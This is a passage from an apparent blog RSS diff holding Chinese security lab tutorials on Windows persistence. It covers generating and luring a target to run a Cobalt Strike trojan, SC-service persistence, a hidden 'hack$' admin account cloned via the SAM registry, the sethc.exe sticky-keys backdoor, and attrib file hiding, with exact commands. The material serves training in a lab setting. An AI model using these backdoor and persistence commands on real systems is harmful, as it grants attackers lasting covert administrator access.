+             alt="使用 Cobalt Strike 维持权限：（3） 登录拓扑图左侧下方的CS客户端主机，用户名/密码：administ…"
+             
+             loading="lazy" decoding="async" width="1440" height="937"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-2ee29fb530e6.webp">
+        <img src="/images/security/sec-2ee29fb530e6.webp"
+             alt="使用 Cobalt Strike 维持权限：（3） 登录拓扑图左侧下方的CS客户端主机，用户名/密码：administ…"
+             
+             loading="lazy" decoding="async" width="858" height="465"/>
+    </a>
+</div>
+</p>
+<h4 id="4-制作木马文件单击菜单栏中攻击生成后门windows-executable选项制作exe木马如图所示弹出windows-executable对话框由于目标系统为64位所以需将使用x64-payload前的复选框选中再单击add按钮添加监听器如图所示在new-listener对话框中输入名字test端口4444单击save按钮如图所示弹出输入对话框单击确定按钮如图所示设置完毕后单击generate按钮如图所示将文件保存至桌面即可如图所示">（4） 制作木马文件。单击菜单栏中【攻击】→【生成后门】→Windows Executable选项，制作exe木马，如图所示。弹出Windows Executable对话框，由于目标系统为64位，所以需将【使用x64 payload】前的复选框选中。再单击Add按钮，添加监听器，如图所示。在New Listener对话框中，输入名字test，端口4444，单击Save按钮，如图所示。弹出【输入】对话框，单击【确定】按钮，如图所示。设置完毕后，单击Generate按钮，如图所示。将文件保存至桌面即可，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-42ae0d81c9a7.webp">
+        <img src="/images/security/sec-42ae0d81c9a7.webp"
+             alt="使用 Cobalt Strike 维持权限：（4） 制作木马文件。单击菜单栏中【攻击】→【生成后门】→Windows …"
+             
+             loading="lazy" decoding="async" width="480" height="411"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-9ffbdd8a9765.webp">
+        <img src="/images/security/sec-9ffbdd8a9765.webp"
+             alt="使用 Cobalt Strike 维持权限：（4） 制作木马文件。单击菜单栏中【攻击】→【生成后门】→Windows …"
+             
+             loading="lazy" decoding="async" width="693" height="463"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-734e98545e4f.webp">
+        <img src="/images/security/sec-734e98545e4f.webp"
+             alt="使用 Cobalt Strike 维持权限：（4） 制作木马文件。单击菜单栏中【攻击】→【生成后门】→Windows …"
+             
+             loading="lazy" decoding="async" width="672" height="447"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-3fbff7283e2e.webp">
+        <img src="/images/security/sec-3fbff7283e2e.webp"
+             alt="使用 Cobalt Strike 维持权限：（4） 制作木马文件。单击菜单栏中【攻击】→【生成后门】→Windows …"
+             
+             loading="lazy" decoding="async" width="889" height="354"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-e49d470644de.webp">
+        <img src="/images/security/sec-e49d470644de.webp"
+             alt="使用 Cobalt Strike 维持权限：（4） 制作木马文件。单击菜单栏中【攻击】→【生成后门】→Windows …"
+             
+             loading="lazy" decoding="async" width="685" height="454"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-a359e02fd7a0.webp">
+        <img src="/images/security/sec-a359e02fd7a0.webp"
+             alt="使用 Cobalt Strike 维持权限：（4） 制作木马文件。单击菜单栏中【攻击】→【生成后门】→Windows …"
+             
+             loading="lazy" decoding="async" width="1162" height="739"/>
+    </a>
+</div>
+</p>
+<h4 id="5-单击桌面左下角开始菜单在搜索框内输入cmd按下回车打开命令窗口如图所示">（5） 单击桌面左下角【开始】菜单，在搜索框内输入cmd，按下回车，打开命令窗口，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-be39b9fe950d.webp">
+        <img src="/images/security/sec-be39b9fe950d.webp"
+             alt="使用 Cobalt Strike 维持权限：（5） 单击桌面左下角【开始】菜单，在搜索框内输入cmd，按下回车，打开命…"
+             
+             loading="lazy" decoding="async" width="745" height="901"/>
+    </a>
+</div>
+</p>
+<h4 id="6-执行命令cd-desktop将目录切换至木马文件所在目录再执行-命令python--m-simplehttpserver-8080使用python开启一个简单的web服务端口为8080如图所示">（6） 执行命令cd Desktop，将目录切换至木马文件所在目录。再执行 命令python -m SimpleHTTPServer 8080，使用Python开启一个简单的web服务，端口为8080，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-29a19183af77.webp">
+        <img src="/images/security/sec-29a19183af77.webp"
+             alt="使用 Cobalt Strike 维持权限：（6） 执行命令cd Desktop，将目录切换至木马文件所在目录。再执行…"
+             
+             loading="lazy" decoding="async" width="961" height="159"/>
+    </a>
+</div>
+</p>
+<h4 id="7-诱骗目标主机下载木马文件登录拓扑图右侧的目标主机用户名密码administratorcom1234双击桌面左侧的google-chrome图标打开浏览器访问cs客户端的web服务192168258080单击页面中的artifactexe文件将其下载到本地如图所示打开下载文件夹双击下载的artifactexe文件单击打开文件-安全警告对话框中的运行按钮运行木马程序如图所示">（7） 诱骗目标主机下载木马文件。登录拓扑图右侧的目标主机，用户名/密码：Administrator/com.1234。双击桌面左侧的Google Chrome图标，打开浏览器，访问CS客户端的web服务192.168.2.5:8080，单击页面中的artifact.exe文件，将其下载到本地，如图所示。打开下载文件夹，双击下载的artifact.exe文件，单击【打开文件-安全警告】对话框中的【运行】按钮，运行木马程序，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-68ef185d5604.webp">
+        <img src="/images/security/sec-68ef185d5604.webp"
+             alt="使用 Cobalt Strike 维持权限：（7） 诱骗目标主机下载木马文件。登录拓扑图右侧的目标主机，用户名/密码…"
+             
+             loading="lazy" decoding="async" width="702" height="502"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-880d76bbea45.webp">
+        <img src="/images/security/sec-880d76bbea45.webp"
+             alt="使用 Cobalt Strike 维持权限：（7） 诱骗目标主机下载木马文件。登录拓扑图右侧的目标主机，用户名/密码…"
+             
+             loading="lazy" decoding="async" width="636" height="154"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-23d65131c47c.webp">
+        <img src="/images/security/sec-23d65131c47c.webp"
+             alt="使用 Cobalt Strike 维持权限：（7） 诱骗目标主机下载木马文件。登录拓扑图右侧的目标主机，用户名/密码…"
+             
+             loading="lazy" decoding="async" width="1330" height="646"/>
+    </a>
+</div>
+</p>
+<h4 id="8-进入cs客户端可以看见目标主机会话已上线如图所示">（8） 进入CS客户端，可以看见目标主机会话已上线，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-e81376a4a06f.webp">
+        <img src="/images/security/sec-e81376a4a06f.webp"
+             alt="使用 Cobalt Strike 维持权限：（8） 进入CS客户端，可以看见目标主机会话已上线，如图所示。 配图 17"
+             
+             loading="lazy" decoding="async" width="1440" height="313"/>
+    </a>
+</div>
+</p>
+<h4 id="9-由于后续操作需要使用system权限因此要进行提权右击会话选择执行提权选项如图所示在弹出的elevate对话框中单击开始按钮如图所示等待几分钟就能获取system权限如图所示">（9） 由于后续操作需要使用system权限，因此要进行提权。右击会话，选择【执行】→【提权】选项，如图所示。在弹出的Elevate对话框中单击【开始】按钮，如图所示。等待几分钟，就能获取system权限，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-dad40042ee2e.webp">
+        <img src="/images/security/sec-dad40042ee2e.webp"
+             alt="使用 Cobalt Strike 维持权限：（9） 由于后续操作需要使用system权限，因此要进行提权。右击会话，选…"
+             
+             loading="lazy" decoding="async" width="1211" height="419"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-5f7f969be515.webp">
+        <img src="/images/security/sec-5f7f969be515.webp"
+             alt="使用 Cobalt Strike 维持权限：（9） 由于后续操作需要使用system权限，因此要进行提权。右击会话，选…"
+             
+             loading="lazy" decoding="async" width="690" height="340"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-ae759976da91.webp">
+        <img src="/images/security/sec-ae759976da91.webp"
+             alt="使用 Cobalt Strike 维持权限：（9） 由于后续操作需要使用system权限，因此要进行提权。右击会话，选…"
+             
+             loading="lazy" decoding="async" width="1440" height="159"/>
+    </a>
+</div>
+</p>
+<h3 id="2-利用扩展脚本维持权限">2. 利用扩展脚本维持权限</h3><h4 id="1-网上有很多公开的cobalt-strike权限维持脚本下面通过实例介绍如何使用脚本进行权限维持从github上搜索脚本下载再通过cobalt-strike中的脚本管理器导入脚本本实验脚本已放入桌面只需将privilegehelpercna文件导入cobalt-strike即可如图所示">（1） 网上有很多公开的Cobalt Strike权限维持脚本，下面通过实例介绍如何使用脚本进行权限维持。从github上搜索脚本下载，再通过Cobalt Strike中的脚本管理器导入脚本。本实验脚本已放入桌面，只需将PrivilegeHelper.cna文件导入Cobalt Strike即可，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-39018ffc054b.webp">
+        <img src="/images/security/sec-39018ffc054b.webp"
+             alt="使用 Cobalt Strike 维持权限：（1） 网上有很多公开的Cobalt Strike权限维持脚本，下面通过实…"
+             
+             loading="lazy" decoding="async" width="192" height="531"/>
+    </a>
+</div>
+</p>
+<h4 id="2-单击cobalt-strike菜单栏中cobalt-strike脚本管理器如图所示单击页面下方load按钮选中桌面的privilegehelpercna文件再单击打开按钮如图所示导入成功如图所示">（2） 单击Cobalt Strike菜单栏中Cobalt Strike→【脚本管理器】，如图所示。单击页面下方Load按钮，选中桌面的PrivilegeHelper.cna文件，再单击【打开】按钮，如图所示。导入成功，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-39668d3079ec.webp">
+        <img src="/images/security/sec-39668d3079ec.webp"
+             alt="使用 Cobalt Strike 维持权限：（2） 单击Cobalt Strike菜单栏中Cobalt Strike→…"
+             
+             loading="lazy" decoding="async" width="467" height="458"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-5b40eefb8107.webp">
+        <img src="/images/security/sec-5b40eefb8107.webp"
+             alt="使用 Cobalt Strike 维持权限：（2） 单击Cobalt Strike菜单栏中Cobalt Strike→…"
+             
+             loading="lazy" decoding="async" width="1440" height="855"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-ad87e9115441.webp">
+        <img src="/images/security/sec-ad87e9115441.webp"
+             alt="使用 Cobalt Strike 维持权限：（2） 单击Cobalt Strike菜单栏中Cobalt Strike→…"
+             
+             loading="lazy" decoding="async" width="829" height="187"/>
+    </a>
+</div>
+</p>
+<h4 id="3-由于之前目标主机下载的远控木马存放路径复杂不好猜测所以直接通过cs的文件管理功能上传远控木马右击目标会话选择目标文件管理如图所示出现文件管理界面选中c盘单击upload按钮出现upload对话框选中需要上传的远控木马文件artifactexe文件再单击打开按钮进行上传如图所示">（3） 由于之前目标主机下载的远控木马存放路径复杂，不好猜测，所以直接通过CS的文件管理功能上传远控木马。右击目标会话，选择【目标】→【文件管理】，如图所示。出现文件管理界面，选中C盘，单击Upload按钮，出现Upload…对话框，选中需要上传的远控木马文件artifact.exe文件，再单击【打开】按钮，进行上传，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-899e14f3a4f3.webp">
+        <img src="/images/security/sec-899e14f3a4f3.webp"
+             alt="使用 Cobalt Strike 维持权限：（3） 由于之前目标主机下载的远控木马存放路径复杂，不好猜测，所以直接通过…"
+             
+             loading="lazy" decoding="async" width="1440" height="460"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-7e8a8b03bbf6.webp">
+        <img src="/images/security/sec-7e8a8b03bbf6.webp"
+             alt="使用 Cobalt Strike 维持权限：（3） 由于之前目标主机下载的远控木马存放路径复杂，不好猜测，所以直接通过…"
+             
+             loading="lazy" decoding="async" width="1440" height="792"/>
+    </a>
+</div>
+</p>
+<h4 id="4-稍过一分多钟在文件管理界面能看见上传的artifactexe文件如图所示为进一步验证木马程序是否上传成功进入目标主机c盘的确存在artifactexe文件如图所示">（4） 稍过一分多钟，在文件管理界面能看见上传的artifact.exe文件，如图所示。为进一步验证木马程序是否上传成功，进入目标主机C盘，的确存在artifact.exe文件，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-e56146260a02.webp">
+        <img src="/images/security/sec-e56146260a02.webp"
+             alt="使用 Cobalt Strike 维持权限：（4） 稍过一分多钟，在文件管理界面能看见上传的artifact.exe文…"
+             
+             loading="lazy" decoding="async" width="1440" height="499"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6ee4ecf934ec.webp">
+        <img src="/images/security/sec-6ee4ecf934ec.webp"
+             alt="使用 Cobalt Strike 维持权限：（4） 稍过一分多钟，在文件管理界面能看见上传的artifact.exe文…"
+             
+             loading="lazy" decoding="async" width="1330" height="535"/>
+    </a>
+</div>
+</p>
+<h4 id="5-返回cs客户端此处导入的是汉化过的脚本所以新增了权限维持的选项此脚本使用前需要设置上传的远控木马的路径目标主机下载的artifactexe文件右击目标会话单击权限维持设置路径选项如图所示在输入对话框的文本框内写入木马文件的路径cartifactexe再单击确定按钮如图所示">（5） 返回CS客户端，此处导入的是汉化过的脚本，所以新增了【权限维持】的选项。此脚本使用前需要设置上传的远控木马的路径（目标主机下载的artifact.exe文件）。右击目标会话，单击【权限维持】→【设置路径】选项，如图所示。在【输入】对话框的文本框内写入木马文件的路径C:\artifact.exe，再单击【确定】按钮，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-30505dc6d0de.webp">
+        <img src="/images/security/sec-30505dc6d0de.webp"
+             alt="使用 Cobalt Strike 维持权限：（5） 返回CS客户端，此处导入的是汉化过的脚本，所以新增了【权限维持】的…"
+             
+             loading="lazy" decoding="async" width="1345" height="472"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-d3b48a4f5156.webp">
+        <img src="/images/security/sec-d3b48a4f5156.webp"
+             alt="使用 Cobalt Strike 维持权限：（5） 返回CS客户端，此处导入的是汉化过的脚本，所以新增了【权限维持】的…"
+             
+             loading="lazy" decoding="async" width="538" height="217"/>
+    </a>
+</div>
+</p>
+<h4 id="6-再根据需要选择对应的权限维持方式即可此实验选择sc服务通过注册服务进行权限维持右击目标会话选择权限维持sc服务如图所示">（6） 再根据需要选择对应的权限维持方式即可，此实验选择SC服务，通过注册服务进行权限维持。右击目标会话，选择【权限维持】→【SC服务】，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-e4d675eb094b.webp">
+        <img src="/images/security/sec-e4d675eb094b.webp"
+             alt="使用 Cobalt Strike 维持权限：（6） 再根据需要选择对应的权限维持方式即可，此实验选择SC服务，通过注册…"
+             
+             loading="lazy" decoding="async" width="1440" height="616"/>
+    </a>
+</div>
+</p>
+<h4 id="7-重启目标主机再次在cs客户端查看测试效果发现每次目标主机重启都会新增会话">（7） 重启目标主机，再次在CS客户端查看测试效果，发现每次目标主机重启都会新增会话。</h4>]]></content:encoded>
+    </item>
+    <item>
+      <title>Windows 权限维持实验</title>
+      <link>https://yuexuan521.github.io/zh/posts/windows%E6%9D%83%E9%99%90%E7%BB%B4%E6%8C%81%E5%AE%9E%E9%AA%8C/</link>
+      <pubDate>Mon, 16 Feb 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/windows%E6%9D%83%E9%99%90%E7%BB%B4%E6%8C%81%E5%AE%9E%E9%AA%8C/</guid>
+      <description>利用Windows系统自带的net user、copy、attrib命令，通过搭配命令相关参数达到对Windows系统权限维持的目的。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>利用Windows系统自带的net user、copy、attrib命令，通过搭配命令相关参数达到对Windows系统权限维持的目的。</p>
+<h2 id="知识点">【知识点】</h2><p>掌握隐藏账户的创建与发现、shift后门实现及程序文件隐藏命令。</p>
+<h2 id="实验原理">【实验原理】</h2><p>通过Windows系统自带的命令及功能进行巧妙运用，进一步实现对Windows系统权限的维持。</p>
+<h2 id="实验设备">【实验设备】</h2><ul>
+<li>主机终端：Windows2008主机*1台。</li>
+</ul>
+<h2 id="实验思路">【实验思路】</h2><ol>
+<li>隐藏系统用户。</li>
+<li>Shift后门。</li>
+<li>隐藏文件。</li>
+</ol>
+<h2 id="实验步骤">【实验步骤】</h2><h3 id="1-隐藏系统用户">1. 隐藏系统用户</h3><h4 id="1-登录操作机用户名密码administratorcom1234单击桌面左下角的开始菜单在搜索框内输入cmd打开命令窗口如图所示创建用户账号并属于管理员组执行命令如下">（1） 登录操作机，用户名/密码：administrator/com.1234。单击桌面左下角的【开始】菜单，在搜索框内输入cmd，打开命令窗口，如图所示。创建用户账号并属于管理员组，执行命令如下：</h4><div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">net user hack$ 123456Pp. /add &amp;&amp; net localgroup administrators hack$ /add
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>用户名后面加$时，说明该账户属于隐藏账户，执行命令net user，查看账户时并未显示出该账户，如图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-e03d0e6ac3cf.webp">
+        <img src="/images/security/sec-e03d0e6ac3cf.webp"
+             alt="Windows 权限维持实验：（1） 登录操作机，用户名/密码：administrator/com.1234。单击桌面…"
+             
+             loading="eager" decoding="async" fetchpriority="high" width="609" height="724"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-831462106448.webp">
+        <img src="/images/security/sec-831462106448.webp"
+             alt="Windows 权限维持实验：（1） 登录操作机，用户名/密码：administrator/com.1234。单击桌面…"
+             
+             loading="lazy" decoding="async" width="952" height="373"/>
+    </a>
+</div>
+</p>
+<h4 id="2-查看通过命令创建的隐藏账户右击桌面左侧的计算机选择管理g选项如图所示依次双击配置本地用户和组用户可以查看到hack用户如图所示">（2） 查看通过命令创建的隐藏账户。右击桌面左侧的【计算机】，选择【管理(G)】选项，如图所示。依次双击【配置】→【本地用户和组】→【用户】，可以查看到hack$用户，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6c68493ba18c.webp">
+        <img src="/images/security/sec-6c68493ba18c.webp"
+             alt="Windows 权限维持实验：（2） 查看通过命令创建的隐藏账户。右击桌面左侧的【计算机】，选择【管理(G)】选项，如…"
+             
+             loading="lazy" decoding="async" width="305" height="334"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-2250fdd96b2c.webp">
+        <img src="/images/security/sec-2250fdd96b2c.webp"
+             alt="Windows 权限维持实验：（2） 查看通过命令创建的隐藏账户。右击桌面左侧的【计算机】，选择【管理(G)】选项，如…"
+             
+             loading="lazy" decoding="async" width="979" height="454"/>
+    </a>
+</div>
+</p>
+<h4 id="3-这时可通过注册表克隆用户使用命令和服务器管理器查看都无法发现此类用户在上述已经通过命令创建了hack隐藏用户的基础上执行命令regeditexe打开注册表如图所示从注册表按照路径hkey_local_machinesamsamdomainsaccountusersnames找到隐藏用户hack其中000001f4是administrator账户在系统中的权限值000003e8是hack账户在系统中的权限值如图所示">（3） 这时可通过注册表克隆用户，使用命令和服务器管理器查看都无法发现此类用户。在上述已经通过命令创建了hack隐藏用户的基础上，执行命令regedit.exe，打开注册表，如图所示。从注册表按照路径HKEY_LOCAL_MACHINE\SAM\SAM\Domains\Account\Users\Names\找到隐藏用户hack。其中000001F4是Administrator账户在系统中的权限值，000003E8是hack$账户在系统中的权限值，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-59f5d6af16d2.webp">
+        <img src="/images/security/sec-59f5d6af16d2.webp"
+             alt="Windows 权限维持实验：（3） 这时可通过注册表克隆用户，使用命令和服务器管理器查看都无法发现此类用户。在上述已…"
+             
+             loading="lazy" decoding="async" width="441" height="54"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-0563c53f1d96.webp">
+        <img src="/images/security/sec-0563c53f1d96.webp"
+             alt="Windows 权限维持实验：（3） 这时可通过注册表克隆用户，使用命令和服务器管理器查看都无法发现此类用户。在上述已…"
+             
+             loading="lazy" decoding="async" width="1023" height="717"/>
+    </a>
+</div>
+</p>
+<h4 id="4-分别右键000001f4000003e8hack三项选择导出e选项如图所示将对应值从注册表中导出到桌面上为了区分导出的值把对应的导出值命名与注册表一致单击保存按钮如图所示">（4） 分别右键000001F4、000003E8、hack$三项，选择【导出(E)】选项，如图所示。将对应值从注册表中导出到桌面上，为了区分导出的值，把对应的导出值命名与注册表一致，单击【保存】按钮，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-88b268ed48a9.webp">
+        <img src="/images/security/sec-88b268ed48a9.webp"
+             alt="Windows 权限维持实验：（4） 分别右键000001F4、000003E8、hack$三项，选择【导出(E)】选…"
+             
+             loading="lazy" decoding="async" width="270" height="311"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-d76fd7abb8c4.webp">
+        <img src="/images/security/sec-d76fd7abb8c4.webp"
+             alt="Windows 权限维持实验：（4） 分别右键000001F4、000003E8、hack$三项，选择【导出(E)】选…"
+             
+             loading="lazy" decoding="async" width="825" height="754"/>
+    </a>
+</div>
+</p>
+<h4 id="5-注册表三项值全部导出后如图所示000001f4000003e8hack">（5） 注册表三项值全部导出后，如图所示。(000001F4、000003E8、hack$)</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-f68f82ac0835.webp">
+        <img src="/images/security/sec-f68f82ac0835.webp"
+             alt="Windows 权限维持实验：（5） 注册表三项值全部导出后，如图所示。(000001F4、000003E8、hack…"
+             
+             loading="lazy" decoding="async" width="184" height="481"/>
+    </a>
+</div>
+</p>
+<h4 id="6-右击000001f4reg文件单击编辑选项打开该文件如图所示用同样方式打开文件将000003e8reg文件中f字段的值替换成000001f4reg文件中f字段的值进行保存如图所示">（6） 右击000001F4.reg文件，单击【编辑】选项打开该文件，如图所示。用同样方式打开文件，将000003E8.reg文件中“F”字段的值替换成000001F4.reg文件中“F”字段的值，进行保存,如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-c7be6c432b16.webp">
+        <img src="/images/security/sec-c7be6c432b16.webp"
+             alt="Windows 权限维持实验：（6） 右击000001F4.reg文件，单击【编辑】选项打开该文件，如图所示。用同样方…"
+             
+             loading="lazy" decoding="async" width="985" height="622"/>
+    </a>
+</div>
+</p>
+<h4 id="7-使用net-user-hack-del命令删除hack用户如图所示">（7） 使用net user hack$ /del命令删除hack$用户，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-ca6fca391be7.webp">
+        <img src="/images/security/sec-ca6fca391be7.webp"
+             alt="Windows 权限维持实验：（7） 使用net user hack$ /del命令删除hack$用户，如图所示。 配…"
+             
+             loading="lazy" decoding="async" width="523" height="82"/>
+    </a>
+</div>
+</p>
+<h4 id="8-分别双击导出的000003e8reg和hackreg文件单击是y以及确定按钮进行创建用户如图所示">（8） 分别双击导出的000003E8.reg和hack$.reg文件，单击【是(Y)】以及【确定】按钮进行创建用户，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-b03930d033b0.webp">
+        <img src="/images/security/sec-b03930d033b0.webp"
+             alt="Windows 权限维持实验：（8） 分别双击导出的000003E8.reg和hack$.reg文件，单击【是(Y)】…"
+             
+             loading="lazy" decoding="async" width="834" height="226"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-95de8da52b48.webp">
+        <img src="/images/security/sec-95de8da52b48.webp"
+             alt="Windows 权限维持实验：（8） 分别双击导出的000003E8.reg和hack$.reg文件，单击【是(Y)】…"
+             
+             loading="lazy" decoding="async" width="810" height="174"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-9be3c2706088.webp">
+        <img src="/images/security/sec-9be3c2706088.webp"
+             alt="Windows 权限维持实验：（8） 分别双击导出的000003E8.reg和hack$.reg文件，单击【是(Y)】…"
+             
+             loading="lazy" decoding="async" width="828" height="223"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-60f9e223b03c.webp">
+        <img src="/images/security/sec-60f9e223b03c.webp"
+             alt="Windows 权限维持实验：（8） 分别双击导出的000003E8.reg和hack$.reg文件，单击【是(Y)】…"
+             
+             loading="lazy" decoding="async" width="784" height="169"/>
+    </a>
+</div>
+</p>
+<h4 id="9-通过这种方式创建的用户只能通过执行命令net-user-hack以及查看注册表来进行发现隐藏账户">（9） 通过这种方式创建的用户只能通过执行命令net user hack$以及查看注册表来进行发现隐藏账户。</h4><h3 id="2-shift后门">2. shift后门</h3><p>利用shift后门进行权限维持是一种比较经典的维权方法，按照C:\Windows\System32路径找到sethc.exe程序。通过执行DOS命令复制cmd.exe程序名称命名为sethc.exe并且把原来的sethc.exe替换掉。在登录界面的时候连续按下5次Shift键，系统就会以system权限运行cmd.exe。此时cmd.exe程序就具有了管理员权限了，如此一来，只要利用cmd加一个管理员用户就可以登录进去，实现隐藏后门。</p>
+<h4 id="1-运行命令窗口并执行命令copy-cwindowssystem32cmdexe-cwindowssystem32sethcexe覆盖时输入yes如图所示">（1） 运行命令窗口并执行命令copy C:\Windows\System32\cmd.exe C:\Windows\System32\sethc.exe，覆盖时输入yes，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-1a6589cf9ea6.webp">
+        <img src="/images/security/sec-1a6589cf9ea6.webp"
+             alt="Windows 权限维持实验：（1） 运行命令窗口并执行命令copy C:\Windows\System32\cmd.…"
+             
+             loading="lazy" decoding="async" width="964" height="112"/>
+    </a>
+</div>
+</p>
+<h4 id="2-在注销或重启系统在登录账号的时候直接按5次shift键出现命令窗口如图所示">（2） 在注销或重启系统在登录账号的时候，直接按5次Shift键，出现命令窗口，如图所示。</h4><h4 id="windows-权限维持实验3-以system权限创建一个hack管理员账号执行命令net-user-hack3-以system权限创建一个hack管理员账号执行命令net-user-hack-123456-add和net-localgroup-administrators-hack-add并执行命令net-localgroup-administrators查看hack账号所属组如图所示"><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-0b64abe3769b.webp">
+        <img src="/images/security/sec-0b64abe3769b.webp"
+             alt="Windows 权限维持实验：（3) 以system权限创建一个hack管理员账号，执行命令net user hack…"
+             
+             loading="lazy" decoding="async" width="1440" height="1211"/>
+    </a>
+</div>
+（3) 以system权限创建一个hack管理员账号，执行命令net user hack 123456 /add和net localgroup administrators hack /add，并执行命令net localgroup administrators，查看hack账号所属组，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-4d543bd48e7a.webp">
+        <img src="/images/security/sec-4d543bd48e7a.webp"
+             alt="Windows 权限维持实验：（3) 以system权限创建一个hack管理员账号，执行命令net user hack…"
+             
+             loading="lazy" decoding="async" width="718" height="445"/>
+    </a>
+</div>
+</p>
+<h4 id="4-创建hack账户后关闭命令窗口单击取消按钮按ctrlaltdelete登录登录页面显示出创建的hack账户如图所示">（4） 创建hack账户后，关闭命令窗口，单击【取消】按钮，按CTRL+ALT+DELETE登录，登录页面显示出创建的hack账户，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-b5dae6053e3a.webp">
+        <img src="/images/security/sec-b5dae6053e3a.webp"
+             alt="Windows 权限维持实验：（4） 创建hack账户后，关闭命令窗口，单击【取消】按钮，按CTRL&#43;ALT&#43;DELE…"
+             
+             loading="lazy" decoding="async" width="487" height="364"/>
+    </a>
+</div>
+</p>
+<h4 id="5-单击hack用户输入密码123456进行登录打开命令终端查看当前登录用户身份如图所示">（5） 单击hack用户，输入密码123456进行登录，打开命令终端查看当前登录用户身份，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-f2b460a31e54.webp">
+        <img src="/images/security/sec-f2b460a31e54.webp"
+             alt="Windows 权限维持实验：（5） 单击hack用户，输入密码123456进行登录，打开命令终端查看当前登录用户身份…"
+             
+             loading="lazy" decoding="async" width="298" height="76"/>
+    </a>
+</div>
+</p>
+<h3 id="3-隐藏文件">3. 隐藏文件</h3><p>当攻击到目标主机后，需要上传木马文件进行提权，为避免上传的木马后门被发现，可以使用attrib命令将文件隐藏。attrib参数：+s设置系统属性，-s取消系统属性；+h设置隐藏属性，-h取消隐藏属性。</p>
+<h4 id="1-切换回administrator管理员用户对c盘的testexe文件进行操作演示实现文件隐藏进入c盘找到testtxt文件所属目录后输入cmd如图所示">（1） 切换回administrator管理员用户，对C盘的test.exe文件进行操作演示，实现文件隐藏。进入C盘找到test.txt文件所属目录后输入cmd，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-3b360d5cdc87.webp">
+        <img src="/images/security/sec-3b360d5cdc87.webp"
